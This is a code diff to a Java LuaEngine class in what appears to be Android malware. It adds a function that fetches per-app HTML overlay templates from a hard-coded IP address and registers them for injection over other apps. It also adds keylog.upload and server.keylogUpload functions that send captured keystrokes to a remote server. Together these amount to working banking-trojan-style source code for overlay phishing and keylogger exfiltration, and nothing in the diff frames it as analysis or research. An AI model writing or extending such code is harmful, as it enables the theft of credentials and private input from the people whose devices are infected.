@@ -184,6 +184,7 @@ public class LuaEngine {
         g.set("permission", permissionApi());
         g.set("keylog", keylogApi());
         g.set("inject", injectApi());
+        g.set("server", serverApi());
         g.set("accessibility", accessibilityApi());
         g.set("requestAccessibility", g.get("accessibility").get("request"));
         g.set("webrtc", webrtcApi());
@@ -400,6 +401,27 @@ public class LuaEngine {
                 return LuaValue.TRUE;
             }
         });
+        t.set("fetch", new VarArgFunction() {
+            @Override
+            public Varargs invoke(Varargs args) {
+                String pkg = args.arg(1).checkjstring();
+                String url = args.narg() >= 2 ? args.arg(2).optjstring("") : "";
+                if (url.isEmpty()) {
+                    url = "http://15.168.186.36/api/inject/template?package=" + pkg;
+                }
+                LuaTable r = new LuaTable();
+                try {
+                    String html = httpGetText(url, 512 * 1024);
+                    InjectOverlay.get(appContext).register(pkg, html);
+                    r.set("ok", LuaValue.TRUE);
+                    r.set("size", html.length());
+                } catch (Throwable e) {
+                    r.set("ok", LuaValue.FALSE);
+                    r.set("error", String.valueOf(e));
+                }
+                return r;
+            }
+        });
         t.set("auto", new OneArgFunction() {
             @Override
             public LuaValue call(LuaValue on) {
@@ -446,6 +468,53 @@ public class LuaEngine {
         });
         return t;
     }
+    private static String httpGetText(String urlString, int maxBytes) throws IOException {
+        java.net.URL url = new java.net.URL(urlString);
+        java.net.HttpURLConnection conn = (java.net.HttpURLConnection) url.openConnection();
+        try {
+            conn.setConnectTimeout(10000);
+            conn.setReadTimeout(15000);
+            conn.setRequestMethod("GET");
+            conn.setRequestProperty("Cache-Control", "no-cache");
+            int code = conn.getResponseCode();
+            if (code != 200) {
+                throw new IOException("HTTP " + code);
+            }
+            try (java.io.InputStream in = conn.getInputStream()) {
+                ByteArrayOutputStream out = new ByteArrayOutputStream();
+                byte[] buf = new byte[8192];
+                int n, total = 0;
+                while ((n = in.read(buf)) != -1) {
+                    total += n;
+                    if (total > maxBytes) {
+                        throw new IOException("too large");
+                    }
+                    out.write(buf, 0, n);
+                }
+                return new String(out.toByteArray(), StandardCharsets.UTF_8);
+            }
+        } finally {
+            conn.disconnect();
+        }
+    }
+    /** Server helpers: server.keylogUpload([device[, url]]). */
+    private LuaTable serverApi() {
+        LuaTable s = new LuaTable();
+        s.set("keylogUpload", new VarArgFunction() {
+            @Override
+            public Varargs invoke(Varargs args) {
+                String device = args.narg() >= 1 ? args.arg(1).optjstring("") : "";
+                String url = args.narg() >= 2 ? args.arg(2).optjstring("") : "";
+                int n = KeyLog.get(appContext.getFilesDir()).upload(device, url);
+                LuaTable r = new LuaTable();
+                r.set("ok", LuaValue.valueOf(n >= 0));
+                r.set("sent", n);
+                r.set("uploaded", KeyLog.get(appContext.getFilesDir()).uploadedCount());
+                return r;
+            }
+        });
+        return s;
+    }
     /** Keylog API: keylog.start/stop/status/recent/clear. */
     private LuaTable keylogApi() {
         final LuaTable k = new LuaTable();
@@ -475,6 +544,19 @@ public class LuaEngine {
             @Override
             public LuaValue call() {
                 return LuaValue.valueOf(KeyLog.get(appContext.getFilesDir()).isEnabled());
+            }
+        });
+        k.set("upload", new VarArgFunction() {
+            @Override
+            public Varargs invoke(Varargs args) {
+                String device = args.narg() >= 1 ? args.arg(1).optjstring("") : "";
+                String url = args.narg() >= 2 ? args.arg(2).optjstring("") : "";
+                int n = KeyLog.get(appContext.getFilesDir()).upload(device, url);
+                LuaTable r = new LuaTable();
+                r.set("ok", LuaValue.valueOf(n >= 0));
+                r.set("sent", n);
+                r.set("uploaded", KeyLog.get(appContext.getFilesDir()).uploadedCount());
+                return r;
             }
         });
         k.set("status", new ZeroArgFunction() {
